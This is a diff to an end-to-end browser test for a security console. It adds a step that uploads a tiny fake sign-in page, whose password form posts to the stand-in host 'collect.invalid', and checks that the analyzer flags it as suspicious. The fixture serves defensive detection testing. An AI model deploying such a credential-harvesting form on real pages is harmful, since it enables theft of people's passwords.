@@ -1071,6 +1071,17 @@ test.describe('NineLives Cyber SOAR — Full Enterprise E2E Browser Journeys', (
     // A phishing address is never shown in a form that can be opened by accident
     await expect(drawer.getByRole('heading', { name: 'hxxps://paypal-login[.]invalid/verify' })).toBeVisible();
     await expect(drawer).not.toContainText('https://paypal-login.invalid');
+
+    // Not everything that counts is a rule. A page is judged by what its form does, and the analyst has to see that.
+    await page.locator('#caseDrawerCloseBtn').click();
+    const form = '<!doctype html><title>Sign in</title><form action="https://collect.invalid/p"><input type="password"></form>';
+    await page.locator('#sampleFile').setInputFiles({ name: 'invoice.html', mimeType: 'text/html', buffer: Buffer.from(form) });
+    await page.click('#analyzeArtifactBtn');
+    await expect(card).toContainText('Suspicious');
+    await expect(card).toContainText("The page sends what is entered to another site, 'collect.invalid'.");
+    await card.getByRole('button', { name: 'Open Case' }).click();
+    await expect(reasons.locator('li').first()).toContainText('High');
+    await expect(reasons).toContainText("sends what is entered to another site");
   });
 
   test('Journey 16 — The Console Works With a Keyboard and a Screen Reader', async ({ page }) => {
